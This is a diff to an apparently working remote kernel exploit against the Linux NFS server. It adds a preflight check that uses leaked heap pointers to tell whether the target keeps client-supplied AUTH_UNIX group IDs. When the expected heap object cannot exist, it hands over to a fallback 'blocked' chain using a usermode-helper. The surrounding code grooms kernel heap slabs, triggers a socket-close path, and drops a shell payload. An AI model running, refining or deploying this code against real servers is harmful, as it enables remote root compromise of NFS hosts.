@@ -177,6 +177,14 @@ MARCH_BUDGET = int(os.environ.get("TF_MARCH_BUDGET", "256"))
 if STRICT_MARCH:
     MARCH_BUDGET = max(MARCH_BUDGET, 256)
 DISC_MARKS = int(os.environ.get("TF_DISCOVER_MARKS", "48"))
+# Fail-fast gate: on a target whose auth.unix.gid cache is served (rpc.mountd
+# or rpc.idmapd), svcauth_unix_set_client() replaces the 14-gid wire cred with
+# the server's cached groups for that uid.  Unknown uids then get a kmalloc-8
+# groups_alloc(0), so no 64-byte group_info ever reaches the slot.  The first
+# victim already shows it: ~38 64-aligned gi on a healthy target, ~5 (chance)
+# on a replaced one.
+PREFLIGHT = os.environ.get("TF_PREFLIGHT", "1") in ("1", "yes", "true")
+PREFLIGHT_MIN_GI = int(os.environ.get("TF_PREFLIGHT_MIN_GI", "20"))
 ARM_DATALEN = int(os.environ.get("TF_ARM_DATALEN", "4096"))   # ARM_DATALEN
 BOOT_ID = os.environ.get("BOOT_ID", "t%d" % int(time.time()))
 JSONL = os.environ.get("TF_LIVE_JSONL",
@@ -2208,7 +2216,115 @@ def cand_is_armed(trips, t):
     return False
 
 
+def gid_census(ch, blob, offmap, ot, sid=None):
+    """Wire-only: did the target keep our AUTH_UNIX gids?  Accumulating.
+
+    svcauth_unix_set_client() runs for every non-NULL nfsd RPC and, when a
+    userspace listener (rpc.mountd --manage-gids / rpc.idmapd) serves the
+    auth.unix.gid cache, REPLACES rq_cred.cr_group_info with the server's
+    group_info for cr_uid.  For a uid absent from the server's passwd/group
+    database that is groups_alloc(0): a kmalloc-8 object, ngroups=0.
+    copy_cred() then stores that object, so the kmalloc-64 triplet the
+    endgame needs cannot exist.
+
+    The census runs on each endgame victim's own wire map, i.e. it allocates
+    nothing and perturbs nothing.  (An earlier version built a throwaway
+    victim before the slide; its leaked 42-slot session then landed the first
+    slide groom on the wrong page -- measured "0 record(s), broken grid" and
+    "arm of pair 41->29 was not stored" -- and destroying it panicked the
+    kernel in free_client().)  It is wire-only: 64-alignment of the leaked gi
+    pointers is the discriminator (a real 64-byte group_info is always
+    64-aligned; a replaced 8-byte groups_alloc(0) is aligned only 1/8 of the
+    time).  A single victim may expose only a handful of creds, so the
+    counters accumulate; `blocked` stays None until the evidence is real.
+    TF_KC adds the ngroups sample to the record.
+    """
+    trip, gis = triplets_from_blob(blob or b"", offmap, ot)
+    ncred = 0
+    samples = []
+    # Uids whose *replacement* group_info is 64-byte sized (ngroups 7..14):
+    # the only foothold that could turn a blocked target into a working
+    # over-release of the auth.unix.gid cache object (see
+    # probe_gid_overrelease.py).  On an unknown-uid target this stays empty.
+    gid64 = []
+    for oj in sorted(offmap.values()):
+        if oj <= ot:
+            continue
+        r = parse_rec(blob or b"", ot, oj)
+        if r and r["gi"] and r["flavor"] == 1:
+            ncred += 1
+            if r["gi"] in gis and len(gid64) < 16:
+                ng = None
+                if KCX.on:
+                    try:
+                        ng = struct.unpack_from(
+                            "<I", KCX.read(r["gi"], 8), 4)[0]
+                    except ValueError:
+                        ng = None
+                # Without kcore, alignment alone is advisory (1/8 of the
+                # kmalloc-8 replacement objects land on a 64-byte boundary).
+                if ng is None or 7 <= ng <= 14:
+                    gid64.append(r["uid"])
+            if KCX.on and len(samples) < 4:
+                try:
+                    samples.append(struct.unpack_from(
+                        "<I", KCX.read(r["gi"], 8), 4)[0])
+                except ValueError:
+                    pass
+    aligned = len(gis)
+    acc = getattr(ch, "_tf2_gid_acc", None)
+    if acc is None:
+        acc = dict(victims=0, candidates=0, aligned=0, triplets=0,
+                   ngroups=[], gid64=[], blocked=None)
+        ch._tf2_gid_acc = acc
+    acc["victims"] += 1
+    acc["candidates"] += ncred
+    acc["aligned"] += aligned
+    acc["triplets"] += len(trip)
+    if samples and len(acc["ngroups"]) < 8:
+        acc["ngroups"].extend(samples)
+    for u in gid64:
+        if u not in acc["gid64"] and len(acc["gid64"]) < 16:
+            acc["gid64"].append(u)
+    # A real 64-byte group_info is always 64-aligned, so a healthy target is
+    # aligned == candidates; the 1/8 chance alignment of a kmalloc-8 object
+    # needs >=10 visible creds before "mostly unaligned" means anything.
+    block_min = max(10, PREFLIGHT_MIN_GI // 2)
+    if acc["triplets"] > 0 or (acc["candidates"] >= PREFLIGHT_MIN_GI
+                               and acc["aligned"] * 2 >= acc["candidates"]):
+        acc["blocked"] = False
+    elif (acc["candidates"] >= block_min
+          and acc["aligned"] * 2 < acc["candidates"]):
+        acc["blocked"] = True
+    blocked = acc["blocked"]
+    why = (
+        "gid preflight: only %d/%d visible slot creds over %d victim(s) "
+        "point at a 64-byte group_info.  This target replaces the AUTH_UNIX "
+        "wire gids: svcauth_unix_set_client() served auth.unix.gid "
+        "(rpc.mountd --manage-gids / rpc.idmapd), and uid(s) without local "
+        "groups got groups_alloc(0) (ngroups sample %s).  The kmalloc-64 "
+        "triplet cannot exist here; run mountd WITHOUT --manage-gids and "
+        "without rpc.idmapd, or use another target.  (64-byte replacement "
+        "group_infos seen for uids: %s -- empty means no over-release "
+        "foothold either.)"
+        % (acc["aligned"], acc["candidates"], acc["victims"], acc["ngroups"],
+           acc.get("gid64", []))
+    ) if blocked else None
+    verdict = dict(blocked=blocked, why=why,
+                   sid=None if sid is None else sid.hex(),
+                   candidates=ncred, aligned=aligned, triplets=len(trip),
+                   ngroups=samples, gid64_uids=sorted(set(gid64)),
+                   anchor_off=hx(ot),
+                   total_candidates=acc["candidates"],
+                   total_aligned=acc["aligned"],
+                   total_triplets=acc["triplets"],
+                   victims=acc["victims"])
+    rec("gid_preflight", **{k: v for k, v in verdict.items() if k != "why"})
+    return verdict
+
+
 def run_endgame(ch, args):
+    global TRIGGERED
     forced = os.environ.get("TF_SLIDE_FORCE", "")
     need_slide = not forced
     ch.p0()
@@ -2250,6 +2366,33 @@ def run_endgame(ch, args):
         ch.map_offsets(sid, offmap)
         rec("map", k=k, mapped=len(offmap), anchor=info.get("anchor"),
             anchor_off=hx(info.get("anchor_off")), records=info.get("records"))
+        # Fail fast on a target that replaces our wire gids: the real
+        # victim maps answer it with no extra allocation.  Counters
+        # accumulate across victims; a blocked target aborts before the
+        # (expensive) triplet hunt as soon as the evidence is decisive.
+        if (PREFLIGHT and not getattr(ch, "_tf2_gid_census", False)
+                and info.get("anchor_off") is not None):
+            verdict = gid_census(ch, _blob0, offmap,
+                                 info.get("anchor_off"), sid)
+            if verdict.get("blocked") is not None:
+                ch._tf2_gid_census = True
+            if verdict.get("blocked"):
+                # The target replaces the AUTH_UNIX gids, so the preserved
+                # chain's kmalloc-64 triplet cannot exist.  Hand over to the
+                # blocked branch (conn-page + usermode-helper) with the slide
+                # already voted; it runs on its own fresh chain.  TF_BLOCKED=0
+                # restores the old fail-fast diagnostic.
+                if os.environ.get("TF_BLOCKED", "1") not in (
+                        "0", "no", "false"):
+                    log("[gid] blocked target -> blocked branch")
+                    rec("blocked_dispatch", sid=sid.hex(), slide=hx(slide))
+                    import blocked_chain
+                    rc = blocked_chain.run(HOST, PORT, slide=slide)
+                    # The blocked branch owns the heap it groomed: never let
+                    # main() tear down this (unrelated) preserved chain.
+                    TRIGGERED = True
+                    return rc
+                raise Z.Abort(verdict["why"])
         if KCX.on and KC_SESS:
             sl = KCX.sess(sid)
             if sl:
@@ -2524,7 +2667,6 @@ def run_endgame(ch, args):
         return 0
     ls = SHELL_LS if PAYLOAD == "shell" else None
     log("[T] closing socket X (XPT_CLOSE -> svc_delete_xprt -> call_xpt_users)")
-    global TRIGGERED
     TRIGGERED = True
     # A stale proof from an earlier run must not be mistaken for success; the
     # helper appends a fresh UUID, so the content changes on every execution.
